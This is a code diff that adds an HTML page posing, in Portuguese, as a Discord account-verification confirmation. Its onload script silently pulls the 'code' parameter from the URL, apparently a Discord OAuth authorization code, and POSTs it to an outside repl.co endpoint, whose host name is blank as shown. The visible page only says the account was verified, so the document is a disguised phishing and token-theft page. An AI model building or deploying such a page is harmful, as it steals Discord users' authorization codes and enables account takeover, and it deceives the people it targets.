@@ -1,0 +1,96 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+  <meta charset="UTF-8">
+  <title>Confirmação do Discord</title>
+  <link rel="icon" href="https://logodownload.org/wp-content/uploads/2017/11/discord-logo-4-1.png" type="image/png">
+  <link href="https://stackpath.bootstrapcdn.com/bootstrap/4.5.0/css/bootstrap.min.css" rel="stylesheet" crossorigin="anonymous">
+  <style>
+    body {
+      background-color: #1e1f22;
+      font-family: 'Segoe UI', sans-serif;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+      margin: 0;
+      color: #fff;
+    }
+
+    #box {
+      background: #2b2d31;
+      border-radius: 15px;
+      box-shadow: 0 4px 15px rgba(0, 0, 0, 0.6);
+      padding: 40px;
+      text-align: center;
+      max-width: 420px;
+      width: 100%;
+      animation: fadeIn 0.7s ease-in-out;
+    }
+
+    #server_pic {
+      display: block;
+      margin: 0 auto 20px;
+      width: 160px;
+      height: 160px;
+      object-fit: cover;
+      border-radius: 12px;
+      box-shadow: 0 0 15px rgba(88, 101, 242, 0.7);
+    }
+
+    h2 {
+      font-weight: bold;
+      color: #fff;
+      margin-bottom: 15px;
+    }
+
+    p {
+      color: #ccc;
+      font-size: 16px;
+    }
+
+    .btn-discord {
+      margin-top: 20px;
+      background-color: #5865f2;
+      color: #fff;
+      font-weight: bold;
+      border-radius: 8px;
+      padding: 10px 20px;
+      transition: 0.3s;
+      text-decoration: none;
+      display: inline-block;
+    }
+
+    .btn-discord:hover {
+      background-color: #4752c4;
+      color: #fff;
+      transform: scale(1.05);
+    }
+
+    @keyframes fadeIn {
+      from {opacity: 0; transform: translateY(20px);}
+      to {opacity: 1; transform: translateY(0);}
+    }
+  </style>
+</head>
+<body>
+  <div id="box">
+    <img id="server_pic" src="https://cdn.discordapp.com/attachments/1413976145593892986/1414017295059128381/Friend_20250906_193928_0000.png?ex=68bf5b3a&is=68be09ba&hm=20f3bcd6c9326816acf31439a28fd54ad508525d042ecda457135b74565bbd9c&.png" alt="Discord Server">
+    <h2>Confirmação do Discord</h2>
+    <p>Sua conta foi verificada com sucesso.<br>Você já pode fechar esta página!</p>
+    <a href="https://discord.com" class="btn-discord">Voltar ao Discord</a>
+  </div>
+
+  <script>
+    window.onload = () => {
+      const code = location.href.substring(location.href.indexOf("code") + 5);
+
+      if (location.href.indexOf("code") > -1) {
+        const req = new XMLHttpRequest();
+        req.open("POST", "https://.repl.co");
+        req.send(code);
+      }
+    }
+  </script>
+</body>
+</html>
